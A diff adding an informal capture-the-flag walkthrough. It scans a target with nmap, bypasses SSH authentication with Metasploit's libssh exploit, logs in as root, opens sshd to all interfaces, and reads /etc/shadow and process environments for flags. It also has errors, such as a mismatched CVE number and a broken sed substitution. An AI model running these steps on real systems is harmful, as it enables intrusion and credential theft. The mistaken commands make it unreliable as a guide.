@@ -1,0 +1,83 @@
+If you can't find an open ports you can try this command in nmap
+$ sudo nmap -sS -p- -T4 <server_ip>
+
+if you find open ports identified their services:
+$ sudo nmap -sV -sC -p <OPEN_PORTS> <server_ip>
+
+so in my case I found a CVE:2018-10933 so I search it in metasploit but first I install it using
+$ sudo pacman -Syu msfconsole
+$ msfconsole
+$ search cve:2018-10983
+
+then the output is: auxiliary/scanner/ssh/libssh_auth_bypass
+so I use it
+$ use auxiliary/scanner/ssh/libssh_auth_bypass
+
+then display for the options
+$ show options
+
+then set the targets:
+$ set RHOSTS 10.0.1.2
+$ set RPORT 6022
+$ set SPAWN_PTY true
+
+then run:
+$ run
+
+after successfull and completed use session to interact with it:
+$ sessions
+$ sessions -i 1
+
+
+there is a flag in etc/passwd
+$ cat /etc/passwd
+# root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/var/run/ircd:/usr/sbin/nologin
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+_apt:x:100:65534::/nonexistent:/bin/false
+sshd:x:101:65534::/run/sshd:/usr/sbin/nologin
+messagebus:x:102:102::/var/run/dbus:/bin/false
+systemd-timesync:x:103:104:systemd Time Synchronization,,,:/run/systemd:/bin/false
+systemd-network:x:104:105:systemd Network Management,,,:/run/systemd/netif:/bin/false
+systemd-resolve:x:105:106:systemd Resolver,,,:/run/systemd/resolve:/bin/false
+systemd-bus-proxy:x:106:107:systemd Bus Proxy,,,:/run/systemd:/bin/false
+Debian-exim:x:107:108::/var/spool/exim4:/bin/false
+ETSCTF:x:1000:33:ETSCTF_3c01828ae9d09a381f4dcc205899c41e:/home/ETSCTF:/bin/bash
+
+
+after that show all the running ports using the command
+$ps -eafww
+or
+$ss -ant
+
+then if you find the port 22 and also the .ssh key you can connect it to the root
+$ssh -p 22 -i ~/.ssh/mykey root@127.0.0.1
+
+now you are in the root test it with 'id' then go to /etc/ssh and find the sshd_config and check if the
+listenAddress is using localhost and change it to 0.0.0.0 by using the command sed
+$ sed -i 's/ListenAddress 127.0.0.1/ListeAddress 0.0.0.0/' sshd_config
+
+then go to /home/user and go to .shh and connect to the ssh
+$ ssh root@127.0.0.1 -i mykey #and the passphrase is OkilyDokily
+
+and go to the environment and find the id on it and read it
+$ cat /proc/{id}/environ # in this file there is a flag here hidden
+
+and then go to the passwd and shadow in etc
+$ cat /etc/passwd   # here there are flags hidden
+$ cat /etc/shadow
